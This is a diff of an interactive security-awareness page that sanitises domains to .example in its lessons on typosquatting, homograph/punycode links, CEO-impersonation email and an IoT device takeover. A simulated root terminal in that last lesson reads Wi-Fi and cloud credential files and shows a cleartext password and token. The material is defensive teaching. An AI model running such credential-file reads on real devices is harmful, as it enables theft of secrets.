+          <div class="typosquat-fix-i"><span>🔑</span><div><strong>Let a password manager fill it.</strong> It refuses to autofill on <code class="ic">nrthwind.example</code> — a silent warning you\'re on the wrong site.</div></div>
         </div>
         <div class="callout grn">Defense: Bookmarks and password-manager autofill both key off the <strong>exact</strong> domain, so a one-letter typo simply fails instead of leading you somewhere dangerous.</div>
       </div>`
@@ -6568,7 +6568,7 @@ match("aaaaaaaaaaaaaaaaaaaaaaaaaaaaa!")
           <div class="b-body">
             <div style="text-align:center;padding:6px 0">
               <div style="font-size:18px;font-weight:700;margin-bottom:8px">🏦 Example Bank</div>
-              <div class="fi" style="margin-bottom:6px">victim@email.com</div>
+              <div class="fi" style="margin-bottom:6px">victim@email.example</div>
               <div class="fi">•••••••••</div>
             </div>
           </div>
@@ -6824,7 +6824,7 @@ match("aaaaaaaaaaaaaaaaaaaaaaaaaaaaa!")
   icon:'🔡', tagline:'Swapping a letter for an identical-looking one from another alphabet, so a fake link reads as the real domain.',
   steps:[
     { title:'A Link That Looks Perfect',
-      desc:'An email invites you to confirm a delivery at <code class="ic">northwind.com</code>. You check the link text carefully, letter by letter, and it spells the real domain exactly. So it must be safe — right?',
+      desc:'An email invites you to confirm a delivery at <code class="ic">northwind.example</code>. You check the link text carefully, letter by letter, and it spells the real domain exactly. So it must be safe — right?',
       html:`<div class="homograph-scene">
         <div class="eml-card">
           <div class="eml-bar"><div class="eml-dots"><div class="eml-dot" style="background:#ff5f57"></div><div class="eml-dot" style="background:#febc2e"></div><div class="eml-dot" style="background:#28c840"></div></div><span>Inbox — Mail</span></div>
@@ -6834,7 +6834,7 @@ match("aaaaaaaaaaaaaaaaaaaaaaaaaaaaa!")
           </div>
           <div class="eml-body">
             <p>Your parcel could not be delivered. Confirm your address to reschedule:</p>
-            <p style="margin-top:10px"><a class="eml-link">https://northwind.com/reschedule →</a></p>
+            <p style="margin-top:10px"><a class="eml-link">https://northwind.example/reschedule →</a></p>
           </div>
         </div>
         <p style="font-size:11px;color:var(--fgm);text-align:center;margin-top:8px">The link text reads exactly like the real domain.</p>
@@ -6849,7 +6849,7 @@ match("aaaaaaaaaaaaaaaaaaaaaaaaaaaaa!")
           <div class="homograph-glyph"><div class="homograph-big">o</div><div class="homograph-tag homograph-tag-ok">what you type</div><div class="homograph-code" id="homograph-c2">U+006F · Latin</div></div>
         </div>
         <div style="text-align:center;margin-top:12px"><button class="cj-btn leg" id="homograph-btn" style="border-radius:8px">🔍 Reveal the real address</button></div>
-        <div class="url-bar" id="homograph-real" style="margin-top:12px;display:none"><span class="lock">🔒</span><span style="font-family:var(--fm)">https://<span style="color:var(--red);font-weight:700">xn--nrthwind-l0a.com</span>/reschedule</span></div>
+        <div class="url-bar" id="homograph-real" style="margin-top:12px;display:none"><span class="lock">🔒</span><span style="font-family:var(--fm)">https://<span style="color:var(--red);font-weight:700">xn--nrthwind-l0a.example</span>/reschedule</span></div>
       </div>`,
       init(viz){
         const btn=viz.querySelector('#homograph-btn');
@@ -6863,11 +6863,11 @@ match("aaaaaaaaaaaaaaaaaaaaaaaaaaaaa!")
       }
     },
     { title:'What the Browser Really Loads',
-      desc:'Behind the scenes every domain is stored in plain ASCII using an encoding called <span class="term" data-tip="Punycode: the ASCII form a browser converts a non-English domain into before looking it up. The real northwind.com and the Cyrillic look-alike turn into completely different punycode strings.">Punycode</span>. The genuine site and the look-alike translate to two totally different real addresses — so they are two different servers, even though your eyes can\'t tell them apart.',
+      desc:'Behind the scenes every domain is stored in plain ASCII using an encoding called <span class="term" data-tip="Punycode: the ASCII form a browser converts a non-English domain into before looking it up. The real northwind.example and the Cyrillic look-alike turn into completely different punycode strings.">Punycode</span>. The genuine site and the look-alike translate to two totally different real addresses — so they are two different servers, even though your eyes can\'t tell them apart.',
       html:`<div class="homograph-scene">
         <div class="homograph-trace">
-          <div class="homograph-trace-row"><span class="homograph-ok">✓ real</span><span class="homograph-mono">northwind.com</span><span class="homograph-arr">→</span><span class="homograph-mono">northwind.com</span></div>
-          <div class="homograph-trace-row"><span class="homograph-bad">✗ fake</span><span class="homograph-mono">n<span style="color:var(--red)">о</span>rthwind.com</span><span class="homograph-arr">→</span><span class="homograph-mono" style="color:var(--red)">xn--nrthwind-l0a.com</span></div>
+          <div class="homograph-trace-row"><span class="homograph-ok">✓ real</span><span class="homograph-mono">northwind.example</span><span class="homograph-arr">→</span><span class="homograph-mono">northwind.example</span></div>
+          <div class="homograph-trace-row"><span class="homograph-bad">✗ fake</span><span class="homograph-mono">n<span style="color:var(--red)">о</span>rthwind.example</span><span class="homograph-arr">→</span><span class="homograph-mono" style="color:var(--red)">xn--nrthwind-l0a.example</span></div>
         </div>
         <div class="callout org">Same-looking text, different <span class="term" data-tip="A string is just a sequence of characters. Two strings can look identical on screen yet be different data underneath.">underlying characters</span> → different Punycode → different website entirely.</div>
       </div>`
@@ -6896,8 +6896,8 @@ match("aaaaaaaaaaaaaaaaaaaaaaaaaaaaa!")
         <div class="eml-card">
           <div class="eml-bar"><div class="eml-dots"><div class="eml-dot" style="background:#ff5f57"></div><div class="eml-dot" style="background:#febc2e"></div><div class="eml-dot" style="background:#28c840"></div></div><span>Inbox — Mail</span></div>
           <div class="eml-flds">
-            <div class="ef"><span class="ef-l">From:</span><span>Robert Chen &lt;rchen@northwind-corp.com&gt;</span></div>
-            <div class="ef"><span class="ef-l">To:</span><span>dana.okafor@northwind.com</span></div>
+            <div class="ef"><span class="ef-l">From:</span><span>Robert Chen &lt;rchen@northwind-corp.example&gt;</span></div>
+            <div class="ef"><span class="ef-l">To:</span><span>dana.okafor@northwind.example</span></div>
             <div class="ef"><span class="ef-l">Subject:</span><span style="font-weight:600">Quick favor — need this today</span></div>
           </div>
           <div class="eml-body">
@@ -6914,8 +6914,8 @@ match("aaaaaaaaaaaaaaaaaaaaaaaaaaaaa!")
         <div class="eml-card">
           <div class="eml-bar"><div class="eml-dots"><div class="eml-dot" style="background:#ff5f57"></div><div class="eml-dot" style="background:#febc2e"></div><div class="eml-dot" style="background:#28c840"></div></div><span>Inbox — Mail</span></div>
           <div class="eml-flds">
-            <div class="ef"><span class="ef-l">From:</span><span>Robert Chen &lt;<span class="flag red" data-tip="The real company is northwind.com. This is northwind-corp.com — a look-alike domain the attacker registered, not the CEO's real address.">rchen@northwind-corp.com</span>&gt;</span></div>
-            <div class="ef"><span class="ef-l">Reply-To:</span><span><span class="flag red" data-tip="Replies would secretly go to a Gmail address, not to the CEO. A mismatched reply-to is a strong sign of impersonation.">r.chen.exec@gmail.com</span></span></div>
+            <div class="ef"><span class="ef-l">From:</span><span>Robert Chen &lt;<span class="flag red" data-tip="The real company is northwind.example. This is northwind-corp.example — a look-alike domain the attacker registered, not the CEO's real address.">rchen@northwind-corp.example</span>&gt;</span></div>
+            <div class="ef"><span class="ef-l">Reply-To:</span><span><span class="flag red" data-tip="Replies would secretly go to a free webmail address, not to the CEO. A mismatched reply-to is a strong sign of impersonation.">r.chen.exec@freemail.example</span></span></div>
             <div class="ef"><span class="ef-l">Subject:</span><span style="font-weight:600">Quick favor — need this today</span></div>
           </div>
           <div class="eml-body">
@@ -7990,7 +7990,7 @@ System → <span class="qinj">tap ignored (view is obscured)</span>
           `<span class="t-prompt">/ #</span> <span class="t-cmd">whoami</span>`,
           `<span class="t-err">root</span>`,
           `<span class="t-prompt">/ #</span> <span class="t-cmd">cat /etc/wpa_supplicant.conf</span>`,
-          `<span class="t-out">ssid="Hansen_Home"</span>`,
+          `<span class="t-out">ssid="HomeNet_5G"</span>`,
           `<span class="t-hi">psk="summer2023!"   ← Wi-Fi password in cleartext</span>`,
           `<span class="t-prompt">/ #</span> <span class="t-cmd">cat /etc/cloud.cfg</span>`,
           `<span class="t-hi">api_key=hc_live_9f3b...  ← cloud account token</span>`
